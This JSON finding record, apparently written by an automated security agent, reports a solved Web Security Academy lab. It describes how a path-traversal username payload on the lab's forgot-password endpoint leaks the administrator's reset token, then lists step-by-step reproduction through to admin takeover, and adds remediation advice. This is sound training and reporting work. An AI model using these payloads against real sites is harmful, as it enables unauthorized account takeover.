@@ -1,0 +1,51 @@
+[
+  {
+    "id": "vh-c4beebb3d50d",
+    "title": "Server-side parameter pollution / path traversal in forgot-password leads to admin account takeover",
+    "category": "server-side parameter pollution / path traversal",
+    "severity": "critical",
+    "confidence": 0.98,
+    "status": "validated",
+    "asset": "0a7a00a70402590f85d10ec400e90087.web-security-academy.net",
+    "endpoint": "https://0a7a00a70402590f85d10ec400e90087.web-security-academy.net/forgot-password",
+    "method": "POST",
+    "parameter": "username",
+    "description": "The POST /forgot-password handler interpolates the user-supplied `username` into a server-side REST URL of the internal User API (/api/internal/v1/users/{username}/field/{field}). Because the value is not sanitized, a crafted username that traverses the path (e.g. `../../v1/users/administrator/field/passwordResetToken#`) rewrites the target route/field. The public API path uses v2 and restricts `field` to `email`, but the traversed v1 route has no such restriction, so the response leaks the administrator's passwordResetToken. Using that token to reset the administrator password allowed logging in as administrator and deleting user carlos via the admin panel.",
+    "impact": "Unauthenticated attacker can obtain the administrator password reset token via parameter pollution/path traversal, reset the administrator password, authenticate as administrator, and perform admin actions (including deleting users). The lab objective was fully achieved. Impact: full account takeover of the administrative account from an unauthenticated position.",
+    "observed_impact": "",
+    "preconditions": "Target exposes POST /forgot-password backed by an internal REST User API; unauthenticated access; valid CSRF token from GET /forgot-password.",
+    "remediation": "Do not interpolate user input into server-side URLs. Treat the username as data: encode it or pass it as a query/body parameter, allow-list the requested field (`email` only) at the v1 route too, and enforce the same field restriction across API versions. Reject path traversal segments (`..`, `#`, `?`) in identifiers and return generic errors.",
+    "references": [],
+    "reproduction": [
+      "GET /forgot-password and extract the hidden csrf token.",
+      "POST /forgot-password with csrf=<token>&username=../../v1/users/administrator/field/passwordResetToken%23 to leak the administrator passwordResetToken.",
+      "GET /forgot-password?passwordResetToken=<token> and extract the password reset form (csrf + token).",
+      "POST /forgot-password?passwordResetToken=<token> with csrf=<token>&passwordResetToken=<leaked>&new-password-1=NewPass123!&new-password-2=NewPass123! (returns 302 to /).",
+      "POST /login with username=administrator&password=<redacted> (returns 302 /my-account and sets an authenticated session).",
+      "GET /admin/delete?username=carlos to demonstrate admin-level impact; GET / shows the lab as Solved."
+    ],
+    "evidence": [
+      {
+        "kind": "note",
+        "title": "",
+        "request": "",
+        "response": "",
+        "notes": "{\"step1_disclosure\": {\"request\": \"POST /forgot-password username=../../../../openapi.json#\", \"status\": 500, \"response_excerpt\": \"User API 2.0.0; path /api/internal/v1/users/{username}/field/{field}\"}, \"step2_token_leak\": {\"request\": \"POST /forgot-password username=../../v1/users/administrator/field/passwordResetToken#\", \"status\": 200, \"response_json\": {\"type\": \"passwordResetToken\", \"result\": \"g1gt3s6e2f6pyyclbspnxbh03iy1umxy\"}}, \"step3_password_reset\": {\"request\": \"POST /forgot-password?passwordResetToken=... with new-password-1/2\", \"status\": 302, \"location\": \"/\"}, \"step4_admin_login\": {\"request\": \"POST /login username=administrator\", \"status\": 302, \"location\": \"/my-account\", \"account_page\": \"Your username is: administrator; Admin panel link present\"}, \"step5_impact\": {\"request\": \"GET /admin/delete?username=carlos\", \"status\": 302, \"location\": \"/admin\", \"lab_status_after\": \"Solved (class is-solved, 'Congratulations, you solved the lab!')\"}}",
+        "path": "",
+        "captured_at": "2026-12-17T11:31:34Z"
+      }
+    ],
+    "cvss_vector": "",
+    "cvss_score": 0,
+    "agent": "worker",
+    "tags": [
+      "server-side-parameter-pollution",
+      "path-traversal",
+      "api",
+      "account-takeover"
+    ],
+    "validation": {},
+    "created_at": "2026-12-17T11:31:34Z",
+    "updated_at": "2026-12-17T11:34:43.617Z"
+  }
+]
